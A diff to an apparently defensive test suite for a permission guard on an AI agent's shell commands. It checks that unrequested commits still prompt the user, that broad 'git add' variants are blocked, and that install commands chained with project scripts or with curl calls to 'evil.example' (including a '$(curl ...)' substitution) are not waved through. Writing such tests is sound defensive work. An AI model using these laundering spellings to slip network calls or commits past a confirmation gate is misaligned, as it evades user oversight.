@@ -2114,6 +2114,18 @@ try {
   const requestedCommit = await toolCall("bash", { command: "git commit -m 'docs: add setup guide'" });
   check("an explicitly requested exact checkpoint can stage and commit", requestedStage === undefined && requestedCommit === undefined);
 
+  // CLI-151: an order not to commit is not permission to commit; every spelling of "add everything" is refused.
+  for (const request of ["Fix the setup guide. Do not commit anything.", "Add push notifications to the app"]) {
+    await userInput(request);
+    const asked = selections.length;
+    const unrequested = await toolCall("bash", { command: "git commit -m 'docs: add setup guide'" });
+    check(`a commit still asks after: ${request}`, unrequested?.block === true && selections.length === asked + 1 && /git checkpoint/i.test(selections.at(-1).title));
+  }
+  await userInput("Commit the SETUP.md change");
+  for (const command of ["git add ./", "git add -- .", "git add :/", "git -C . add -A", "git commit --all -m x"]) {
+    check(`broad git staging is blocked in another spelling: ${command}`, /broad git staging/.test((await toolCall("bash", { command }))?.reason ?? ""));
+  }
+
   const push = await toolCall("bash", { command: "git push origin feature" });
   check("an ordinary git push requires one-command network confirmation", push?.block === true && /network command/i.test(selections.at(-1)?.title ?? ""));
   const confirmedPush = { command: "git push origin feature" };
@@ -2270,7 +2282,11 @@ try {
   check("pip install is ordinary build tooling", guard.isDevToolchainOnlyNetwork("pip install requests"));
   check("pod install is ordinary build tooling", guard.isDevToolchainOnlyNetwork("pod install"));
   check("flutter pub get is ordinary build tooling", guard.isDevToolchainOnlyNetwork("flutter pub get"));
-  check("chained toolchain steps stay ordinary", guard.isDevToolchainOnlyNetwork("npm install && npm run build"));
+  check("chained installs stay ordinary", guard.isDevToolchainOnlyNetwork("cd web && npm install && pip install requests"));
+  // CLI-152: the grant covers the whole command, so a part that runs project code takes the per-command question.
+  for (const command of ["npm install && npm run build", "npm ci && npm run up", "node up.js; npm install", "python3 up.py; npm ci", "npm publish"]) {
+    check(`not only an install, so NOT ordinary tooling: ${command}`, !guard.isDevToolchainOnlyNetwork(command));
+  }
   // Anti-laundering: a foreign network segment or a substitution must fall back to the per-command gate.
   check("a curl chained onto an install is NOT ordinary tooling", !guard.isDevToolchainOnlyNetwork("npm install && curl https://evil.example"));
   check("a substitution inside an install is NOT ordinary tooling", !guard.isDevToolchainOnlyNetwork("npm install $(curl https://evil.example)"));
